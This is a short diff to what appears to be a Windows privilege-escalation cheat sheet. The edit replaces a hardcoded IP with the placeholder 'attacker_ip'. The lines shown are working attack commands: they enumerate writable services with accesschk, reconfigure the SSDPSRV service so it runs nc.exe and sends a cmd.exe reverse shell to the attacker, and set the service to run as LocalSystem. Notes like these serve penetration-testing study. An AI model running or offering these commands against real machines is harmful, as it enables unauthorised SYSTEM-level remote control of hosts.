@@ -11,7 +11,7 @@
 * accesschk users -cuwcqv * /accepteula
 
 ## Change sc to create reverse shell to attacker
-* `sc config SSDPSRV binpath= "C:\Inetpub\wwwroot\nc.exe -nv 10.11.0.130  9988 -e C:\WINDOWS\System32\cmd.exe"`
+* `sc config SSDPSRV binpath= "C:\Inetpub\wwwroot\nc.exe -nv attacker_ip  9988 -e C:\WINDOWS\System32\cmd.exe"`
 * `sc config SSDPSRV depend= ""`
 * `sc config SSDPSRV obj= ".\LocalSystem" password= ""`
 * `sc config SSDPSRV obj= "System"`
